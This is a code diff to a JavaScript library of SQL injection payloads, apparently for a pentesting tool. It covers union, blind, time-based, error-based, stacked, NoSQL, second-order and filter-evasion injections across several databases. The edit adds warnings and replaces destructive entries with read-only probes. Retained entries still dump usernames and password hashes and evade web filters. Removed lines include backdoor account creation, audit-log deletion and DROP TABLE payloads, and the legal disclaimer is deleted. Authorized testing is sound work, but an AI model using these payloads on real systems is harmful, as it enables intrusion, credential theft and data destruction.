@@ -1,3 +1,8 @@
+const MATCHES_ALL_ROWS = 'OR makes the condition true for every row. If the input reaches an UPDATE or DELETE, all rows change, so try it only where you know the query just reads.'
+const CHANGES_DATA = 'Changes data in the database. Run it only against a record you created for the test, with the owner\'s approval, and undo it afterwards.'
+const SECRET_DATA = 'Returns stored credentials. Take one row at most, or count the rows, and redact it in your notes.'
+const HOLDS_CONNECTION = 'Holds a database connection while it waits. Send one at a time; many together can take the site down.'
+
 const SQL_INJECTION_CATEGORIES = {
   UNION_BASED: 'Union-Based',
   BOOLEAN_BLIND: 'Boolean-Based Blind',
@@ -13,177 +18,188 @@ const payloads = {
   UNION_BASED: [
     {
       name: 'Basic Union Select',
-      description: 'Concatenate results from different tables',
-      payload: `' UNION SELECT NULL,NULL,NULL FROM users--`,
-      explanation: 'Uses UNION to append results from another query. Replace NULL count with actual column count.'
+      description: 'Find the number of columns',
+      payload: `' UNION SELECT NULL,NULL,NULL-- -`,
+      explanation: 'Add or remove NULLs until the error goes away. Oracle also needs FROM dual at the end.'
     },
     {
       name: 'Extract User Data',
+      warning: SECRET_DATA,
       description: 'Dump username and password hashes',
-      payload: `' UNION SELECT username, password, email FROM users--`,
+      payload: `' UNION SELECT username, password, email FROM users-- -`,
       explanation: 'Retrieves sensitive data from users table after matching column count.'
     },
     {
-      name: 'Database Version',
-      description: 'Get database version and user info',
-      payload: `' UNION SELECT version(), user(), database()--`,
-      explanation: 'MySQL/PostgreSQL version enumeration. Syntax varies by database.'
+      name: 'Database Version (MySQL)',
+      description: 'Version, user and database name',
+      payload: `' UNION SELECT version(), user(), database()-- -`,
+      explanation: 'For PostgreSQL use version(), current_user, current_database(). For SQL Server use @@version, SYSTEM_USER, DB_NAME().'
     },
     {
       name: 'Table Enumeration',
       description: 'List all tables in database',
-      payload: `' UNION SELECT table_name, table_schema, NULL FROM information_schema.tables--`,
+      payload: `' UNION SELECT table_name, table_schema, NULL FROM information_schema.tables-- -`,
       explanation: 'Enumerates database structure via information_schema (MySQL/PostgreSQL).'
     },
     {
       name: 'Column Enumeration',
       description: 'List columns in specific table',
-      payload: `' UNION SELECT column_name, data_type, NULL FROM information_schema.columns WHERE table_name='users'--`,
+      payload: `' UNION SELECT column_name, data_type, NULL FROM information_schema.columns WHERE table_name='users'-- -`,
       explanation: 'Discovers sensitive columns before targeted extraction.'
     },
     {
       name: 'File Read (MySQL)',
-      description: 'Read local files (if permissions allow)',
-      payload: `' UNION SELECT LOAD_FILE('/etc/passwd'), NULL, NULL--`,
-      explanation: 'MySQL-specific: Requires FILE privilege. Works on Linux systems.'
+      description: 'Read a file on the database server',
+      payload: `' UNION SELECT LOAD_FILE('/etc/hostname'), NULL, NULL-- -`,
+      explanation: 'Needs the FILE privilege, and secure_file_priv must allow the path. Most current servers block it.'
     }
   ],
 
   BOOLEAN_BLIND: [
     {
-      name: 'Length Detection',
-      description: 'Find password length using substring',
-      payload: `' AND (SELECT SUBSTRING(password,1,1) FROM users LIMIT 1)='a'--`,
-      explanation: 'Tests character-by-character. True if first char is "a".'
+      name: 'First Character Check',
+      description: 'Read a value one character at a time',
+      payload: `' AND SUBSTRING((SELECT version()),1,1)='8'-- -`,
+      explanation: 'True when the first character matches. Reading the version proves the point without touching user data.'
     },
     {
-      name: 'Database Version Check',
-      description: 'Verify database type via version string',
-      payload: `' AND SUBSTRING((SELECT version()),1,1)='5'--`,
-      explanation: 'Determines if MySQL 5.x by checking version string start.'
+      name: 'True and False Pair',
+      description: 'Send both and compare the pages',
+      payload: `' AND 1=1-- -
+' AND 1=2-- -`,
+      explanation: 'If the first page looks normal and the second does not, the input reaches the query.'
     },
     {
       name: 'User Existence',
       description: 'Check if user exists in database',
-      payload: `' AND (SELECT COUNT(*) FROM users WHERE username='admin')>0--`,
+      payload: `' AND (SELECT COUNT(*) FROM users WHERE username='admin')>0-- -`,
       explanation: 'Returns true if admin user exists, false otherwise.'
     },
     {
-      name: 'Conditional Response',
-      description: 'Use IF statements for blind testing',
-      payload: `' AND IF((SELECT COUNT(*) FROM users)>0, 1, (SELECT * FROM nonexistent))--`,
-      explanation: 'If true, returns 1. If false, query error reveals information.'
+      name: 'Conditional Error (MySQL)',
+      description: 'Cause an error only when a condition is true',
+      payload: `' AND IF(1=1,(SELECT table_name FROM information_schema.tables),1)-- -`,
+      explanation: 'True makes the subquery return many rows, which is an error. Change to 1=2 and the error goes away.'
     },
     {
-      name: 'Bit-Level Extraction',
-      description: 'Extract ASCII values bit-by-bit',
-      payload: `' AND (SELECT ASCII(SUBSTRING(password,1,1)) & 1 FROM users LIMIT 1)=1--`,
-      explanation: 'Uses bitwise operations for faster binary extraction.'
+      name: 'Half-Split Search',
+      description: 'Find a character in about seven requests',
+      payload: `' AND ASCII(SUBSTRING((SELECT version()),1,1))>52-- -`,
+      explanation: 'Halve the range each time instead of trying every character.'
     }
   ],
 
   TIME_BASED_BLIND: [
     {
-      name: 'Basic Sleep Delay',
-      description: 'Introduce time delay to confirm injection',
-      payload: `' AND SLEEP(5)--`,
-      explanation: 'MySQL: 5-second delay if vulnerable. Total response time reveals boolean.'
+      name: 'Sleep (MySQL)',
+      warning: HOLDS_CONNECTION,
+      description: 'Confirm injection with a delay',
+      payload: `' AND (SELECT 1 FROM (SELECT SLEEP(5))x)-- -`,
+      explanation: 'The inner SELECT makes it wait once. A bare SLEEP(5) can wait once for every row in the table.'
     },
     {
-      name: 'Conditional Sleep',
-      description: 'Sleep only if condition is true',
-      payload: `' AND IF((SELECT COUNT(*) FROM users)>0, SLEEP(5), 0)--`,
-      explanation: 'Delays if table exists. Used for blind enumeration.'
+      name: 'Conditional Sleep (MySQL)',
+      warning: HOLDS_CONNECTION,
+      description: 'Wait only if a condition is true',
+      payload: `' AND (SELECT 1 FROM (SELECT IF(1=1,SLEEP(5),0))x)-- -`,
+      explanation: 'Replace 1=1 with your question. A slow answer means yes.'
     },
     {
-      name: 'Password Extraction via Time',
-      description: 'Extract password character-by-character',
-      payload: `' AND IF(SUBSTRING((SELECT password FROM users LIMIT 1),1,1)='a', SLEEP(5), 0)--`,
-      explanation: 'Each character takes 5 seconds to test. Automate with BURP/Python scripts.'
+      name: 'Value by Delay (MySQL)',
+      warning: HOLDS_CONNECTION,
+      description: 'Read a value one character at a time',
+      payload: `' AND (SELECT 1 FROM (SELECT IF(SUBSTRING(version(),1,1)='8',SLEEP(5),0))x)-- -`,
+      explanation: 'Slow when the character matches. sqlmap can automate this with --technique=T.'
     },
     {
       name: 'WAITFOR (MSSQL)',
+      warning: HOLDS_CONNECTION,
       description: 'MSSQL time-based injection',
-      payload: `'; WAITFOR DELAY '00:00:05'--`,
+      payload: `'; WAITFOR DELAY '00:00:05'-- -`,
       explanation: 'Microsoft SQL Server equivalent to SLEEP().'
     },
     {
       name: 'pg_sleep (PostgreSQL)',
-      description: 'PostgreSQL time-based injection',
-      payload: `'; SELECT pg_sleep(5);--`,
-      explanation: 'PostgreSQL sleep function for time-based blind SQL injection.'
+      warning: HOLDS_CONNECTION,
+      description: 'Delay without needing a second statement',
+      payload: `' AND 1=(SELECT 1 FROM pg_sleep(5))-- -`,
+      explanation: 'Works inside a WHERE clause, so stacked queries are not needed.'
     },
     {
       name: 'Oracle Time Delay',
-      description: 'Oracle time-based injection',
-      payload: `' AND (SELECT CASE WHEN (1=1) THEN dbms_lock.sleep(5) ELSE NULL END FROM dual)--`,
-      explanation: 'Oracle-specific time-based blind SQL injection technique.'
+      warning: HOLDS_CONNECTION,
+      description: 'Delay that works inside a query',
+      payload: `' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('rootbook',5)-- -`,
+      explanation: 'DBMS_LOCK.SLEEP is a procedure and cannot run inside a query. This function can, if the account may use DBMS_PIPE.'
     }
   ],
 
   ERROR_BASED: [
     {
-      name: 'Syntax Error',
-      description: 'Force syntax error to extract data',
-      payload: `' AND extractvalue(1, concat(0x7e, (SELECT password FROM users LIMIT 1)))--`,
-      explanation: 'MySQL error-based: extractvalue() error message leaks query results.'
+      name: 'extractvalue (MySQL)',
+      description: 'Show a value in an XML error',
+      payload: `' AND extractvalue(1, concat(0x7e, (SELECT version())))-- -`,
+      explanation: 'The error message contains the value, cut off after 32 characters.'
     },
     {
-      name: 'Subquery Extraction',
-      description: 'Extract data via error messages',
-      payload: `' AND (SELECT 1 FROM (SELECT COUNT(*), CONCAT((SELECT password), FLOOR(RAND()*2)) FROM users GROUP BY 1) x)--`,
-      explanation: 'Duplicate key error reveals database content.'
+      name: 'updatexml (MySQL)',
+      description: 'The same idea with another function',
+      payload: `' AND updatexml(1, concat(0x7e, (SELECT current_user())), 1)-- -`,
+      explanation: 'Try it when extractvalue is filtered. It fails before anything is updated.'
     },
     {
-      name: 'XML Path (MSSQL)',
+      name: 'Type Conversion (MSSQL)',
       description: 'MSSQL error-based injection',
-      payload: `' AND 1=CONVERT(INT, (SELECT @@version))--`,
+      payload: `' AND 1=CONVERT(INT, (SELECT @@version))-- -`,
       explanation: 'Type conversion error reveals MSSQL version and system info.'
     },
     {
-      name: 'CastingError (PostgreSQL)',
-      description: 'PostgreSQL error-based injection',
-      payload: `'; SELECT CAST((SELECT version()) AS INT);--`,
-      explanation: 'Type mismatch error displays PostgreSQL version.'
+      name: 'Type Conversion (PostgreSQL)',
+      description: 'Show a value in a conversion error',
+      payload: `' AND 1=CAST((SELECT version()) AS INT)-- -`,
+      explanation: 'The error quotes the text that could not be turned into a number.'
     },
     {
-      name: 'Line Comment Errors',
-      description: 'Inject data into error strings',
-      payload: `' AND 1=CAST((SELECT CONCAT(user,password) FROM users LIMIT 1) AS SIGNED)--`,
-      explanation: 'MySQL concat() with type conversion forces error output.'
+      name: 'Type Conversion (Oracle)',
+      description: 'Show a value in a conversion error',
+      payload: `' AND 1=TO_NUMBER((SELECT banner FROM v$version WHERE ROWNUM=1))-- -`,
+      explanation: 'Newer Oracle versions may leave the value out of the message.'
     }
   ],
 
   STACKED_QUERIES: [
     {
-      name: 'Insert Data',
-      description: 'Add new records to database',
-      payload: `'; INSERT INTO users (username, password) VALUES ('hacker', md5('password'));--`,
-      explanation: 'Only works if stacked queries allowed. Creates backdoor account.'
+      name: 'Harmless Second Statement',
+      description: 'Check whether stacked queries work at all',
+      payload: `'; SELECT 1-- -`,
+      explanation: 'No error suggests a second statement is accepted. Confirm with a delay: it changes nothing.'
     },
     {
-      name: 'Update Existing',
-      description: 'Modify existing database records',
-      payload: `'; UPDATE users SET role='admin' WHERE username='attacker';--`,
-      explanation: 'Escalates privileges if stacked queries supported (MSSQL, MySQL w/ multiple statements).'
+      name: 'Update Your Own Test Record',
+      warning: CHANGES_DATA,
+      description: 'Show that data can be changed',
+      payload: `'; UPDATE users SET display_name='rootbook-probe' WHERE username='{YOUR_TEST_USER}'-- -`,
+      explanation: 'Always keep the WHERE clause. Without it, every row changes.'
     },
     {
-      name: 'Delete Records',
-      description: 'Remove data from database',
-      payload: `'; DELETE FROM logs WHERE timestamp < NOW() - INTERVAL 30 DAY;--`,
-      explanation: 'Destroys audit trail. High damage potential.'
+      name: 'Delayed Second Statement (MSSQL)',
+      warning: HOLDS_CONNECTION,
+      description: 'Confirm stacked queries with a delay',
+      payload: `'; IF (1=1) WAITFOR DELAY '00:00:05'-- -`,
+      explanation: 'SQL Server accepts stacked queries with most drivers.'
     },
     {
-      name: 'Create Backup User',
-      description: 'Create administrative backdoor account',
-      payload: `'; CREATE USER 'backdoor'@'%' IDENTIFIED BY 'p@ssw0rd'; GRANT ALL ON *.* TO 'backdoor'@'%';--`,
-      explanation: 'MySQL: Creates rogue admin account with full database access.'
+      name: 'Delayed Second Statement (PostgreSQL)',
+      warning: HOLDS_CONNECTION,
+      description: 'Confirm stacked queries with a delay',
+      payload: `'; SELECT pg_sleep(5)-- -`,
+      explanation: 'Works where the driver sends the text as a simple query.'
     },
     {
-      name: 'Stored Procedure Injection',
-      description: 'Modify stored procedure behavior',
-      payload: `'; DROP PROCEDURE auth_user; CREATE PROCEDURE auth_user(IN u VARCHAR(255)) BEGIN SELECT 1; END;--`,
-      explanation: 'Replaces authentication stored procedure to bypass login.'
+      name: 'Check Your Rights (MSSQL)',
+      description: 'See whether the account is an administrator',
+      payload: `' AND IS_SRVROLEMEMBER('sysadmin')=1-- -`,
+      explanation: 'A true answer shows the full impact, so there is no need to create accounts or change procedures.'
     }
   ],
 
@@ -213,38 +229,37 @@ const payloads = {
       explanation: 'Returns docs where password starts with "a". Blind injection via regex.'
     },
     {
-      name: 'CouchDB Injection',
-      description: 'CouchDB query manipulation',
+      name: 'CouchDB Selector',
+      description: 'Match any document',
       payload: `{"selector": {"username": "admin", "_id": {"$gt": null}}}`,
-      explanation: 'CouchDB: Comparison operators for data extraction.'
+      explanation: 'Everything sorts after null, so the _id condition is always true.'
     }
   ],
 
   SECOND_ORDER: [
     {
       name: 'Stored Injection',
-      description: 'Inject payload in one request, trigger in another',
-      payload: `username: admin'; DROP TABLE users;--
-On next login attempt with this user:`,
-      explanation: 'Payload stored in DB, executed when data retrieved later.'
+      description: 'Save it now, trigger it later',
+      payload: `username: rootbook'||'probe`,
+      explanation: 'If the name later shows as rootbookprobe, the saved value was put into a query. On MySQL use a space instead of ||.'
     },
     {
-      name: 'Email Header Injection',
-      description: 'Inject SQL via email field, trigger on notification',
-      payload: `email: victim@test.com'; UPDATE users SET role='admin';--`,
-      explanation: 'Stored in profile, executed when system sends notifications.'
+      name: 'Profile Field',
+      description: 'Save a quote in a profile field and watch later pages',
+      payload: `email: tester+'probe@pentest.example`,
+      explanation: 'An error in a later email, export or admin page shows that the saved value reaches a query.'
     },
     {
-      name: 'Report Comment Injection',
-      description: 'Inject in comment, execute on report generation',
-      payload: `comment: '); DELETE FROM audit_logs; --`,
-      explanation: 'Triggers when admin generates reports including this comment.'
+      name: 'Comment Used in a Report',
+      description: 'Trigger on report generation',
+      payload: `comment: rootbook' AND 1=CAST((SELECT version()) AS INT)-- -`,
+      explanation: 'An error in the generated report confirms it. It only reads the version.'
     },
     {
-      name: 'Search History Injection',
-      description: 'Store injection in search history, trigger on retrieval',
-      payload: `search_query: test'; UNION SELECT password FROM users; --`,
-      explanation: 'Executes when search history is viewed/exported.'
+      name: 'Saved Search',
+      description: 'Trigger when the saved search is opened',
+      payload: `search_query: rootbook' UNION SELECT version()-- -`,
+      explanation: 'The version shows up in the saved search results. Match the number of columns first.'
     }
   ],
 
@@ -252,44 +267,47 @@ On next login attempt with this user:`,
     {
       name: 'Comment Obfuscation',
       description: 'Hide injection in comments',
-      payload: `' /*!50000UNION*/ SELECT 1,2,3--`,
+      payload: `' /*!50000UNION*/ SELECT 1,2,3-- -`,
       explanation: 'MySQL version-specific comment. WAF may not detect /*! */ syntax.'
     },
     {
       name: 'Case Variation',
       description: 'Alter case to evade filters',
-      payload: `' UnIoN SeLeCt NULL,NULL,NULL--`,
+      payload: `' UnIoN SeLeCt NULL,NULL,NULL-- -`,
       explanation: 'Case-insensitive WAF bypass. Keyword detection fails on mixed case.'
     },
     {
-      name: 'Null Byte Injection',
-      description: 'Insert null bytes to truncate strings',
-      payload: `' OR '1'='1%00--`,
-      explanation: 'Legacy WAF bypass: null byte truncates rest of query in some contexts.'
+      name: 'Newline After a Comment (MySQL)',
+      description: 'Hide the statement on the next line',
+      payload: `'%0AUNION--%20x%0ASELECT%201,2,3--%20-`,
+      explanation: 'MySQL ignores the rest of a comment line, but some filters stop reading there.'
     },
     {
-      name: 'Whitespace Bypass',
-      description: 'Replace spaces with alternatives',
-      payload: `'/*!Or*/'1'='1`,
-      explanation: 'MySQL inline comments instead of spaces. Bypasses "union" detection.'
+      name: 'Comments Instead of Spaces',
+      warning: MATCHES_ALL_ROWS,
+      description: 'Replace spaces with inline comments',
+      payload: `'/**/OR/**/'1'='1`,
+      explanation: 'Every common database treats /**/ as a space.'
     },
     {
       name: 'Hex Encoding',
+      warning: MATCHES_ALL_ROWS,
       description: 'Encode keywords in hexadecimal',
-      payload: `' OR 0x31=0x31--`,
-      explanation: 'Hex 0x31 = "1". Bypasses keyword matching filters.'
+      payload: `' OR 0x31=0x31-- -`,
+      explanation: 'MySQL and SQL Server. Avoids the 1=1 and quoted patterns that simple filters look for.'
     },
     {
       name: 'Double URL Encoding',
+      warning: MATCHES_ALL_ROWS,
       description: 'Encode special characters twice',
-      payload: `%2527%20OR%20%25273%2527%253D%25273`,
-      explanation: 'WAF decodes once, payload decodes again in application.'
+      payload: `%2527%2520OR%2520%25271%2527%253D%25271`,
+      explanation: 'Becomes \' OR \'1\'=\'1 after two rounds of decoding. Works only if the application decodes a second time.'
     },
     {
-      name: 'String Concatenation',
-      description: 'Split keywords across concatenation',
-      payload: `' OR CONCAT('UN','ION') SELECT 1--`,
-      explanation: 'String functions bypass keyword blacklist detection.'
+      name: 'Built-Up String',
+      description: 'Avoid a filtered word inside a string',
+      payload: `' AND username=CONCAT('ad','min')-- -`,
+      explanation: 'Only values can be built this way. Keywords such as UNION cannot.'
     }
   ]
 };
@@ -372,37 +390,3 @@ export const DATABASE_INFO = {
     comments: '--'
   }
 };
-
-export const LEGAL_DISCLAIMER = `
-⚠️  LEGAL DISCLAIMER
-═════════════════════════════════════════════════════════════════════════════
-
-This SQL Injection generator is provided for EDUCATIONAL AND AUTHORIZED
-SECURITY TESTING PURPOSES ONLY.
-
-🚨 ILLEGAL USES:
-• Unauthorized testing on systems you don't own or have written permission to test
-• Stealing, modifying, or deleting data without authorization
-• Bypassing security to gain unauthorized access
-• Using this tool for fraud, extortion, or malicious purposes
-
-⚖️  CONSEQUENCES:
-• Criminal prosecution under the Computer Fraud and Abuse Act (CFAA)
-• Civil liability for damages
-• Imprisonment and substantial fines
-• Permanent criminal record affecting employment and reputation
-
-✅ LEGAL USES:
-• Penetration testing on authorized systems with written permission
-• Educational learning in controlled lab environments
-• Security research and vulnerability disclosure through proper channels
-• Training security professionals in responsible disclosure practices
-
-By using this tool, you acknowledge:
-1. You have explicit written authorization to test any systems
-2. You understand the legal and ethical implications
-3. You will not use this for unauthorized access or malicious purposes
-4. You are solely responsible for any illegal use
-
-For authorized security testing, always obtain written permission first.
-`;
